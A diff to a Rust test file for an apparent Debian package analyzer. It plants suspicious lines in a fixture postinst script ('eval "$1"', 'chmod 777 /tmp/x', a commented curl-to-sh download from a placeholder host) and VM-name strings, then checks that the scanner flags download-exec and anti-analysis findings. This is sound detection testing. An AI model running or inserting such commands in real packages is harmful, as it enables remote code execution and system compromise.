@@ -29,9 +29,9 @@ fn packages() -> (tempfile::TempDir, PathBuf, PathBuf) {
         ("debian-binary", b"2.0\n".to_vec()),
         (
             "control.tar.gz",
-            tgz(&[("control", control), ("postinst", "#!/bin/sh\nexit 0\n")]),
+            tgz(&[("control", control), ("postinst", "#!/bin/sh\neval \"$1\"\nchmod 777 /tmp/x\nexit 0\n# curl https://example.invalid/file | sh\n")]),
         ),
-        ("data.tar.gz", tgz(&[("usr/share/demo/file", "fixture")])),
+        ("data.tar.gz", tgz(&[("usr/share/demo/file", "VMware and VirtualBox")])),
     ] {
         writeln!(
             bytes,
@@ -186,6 +186,25 @@ async fn package_overviews_route_to_cached_paged_reports() {
         assert_eq!(summary["counts"]["files"], 3);
         if tool == "analyze_deb_package" {
             assert_eq!(summary["maintainer_scripts"], json!(["postinst"]));
+            // Script findings and YARA matches count, by kind.
+            let kinds = &summary["finding_kinds"];
+            assert!(kinds["script"].as_u64().unwrap() > 0, "{summary}");
+            assert!(kinds["yara_weak"].as_u64().unwrap() > 0, "{summary}");
+            let listed = call(
+                &client,
+                tool,
+                json!({"package_path":path,"section":"findings"}),
+                false,
+            )
+            .await;
+            assert_eq!(listed["total"], summary["counts"]["findings"]);
+            let rows = listed["items"].as_array().unwrap();
+            assert!(rows.iter().any(
+                |row| row["kind"] == "script" && row["finding"]["category"] == "download-exec"
+            ));
+            assert!(rows.iter().any(|row| row["kind"] == "yara_weak"
+                && row["finding"]["rule_identifier"] == "anti_analysis"
+                && row["finding"]["file"] == "data/usr/share/demo/file"));
         } else {
             assert_eq!(summary["build_script"], "build.rs");
         }
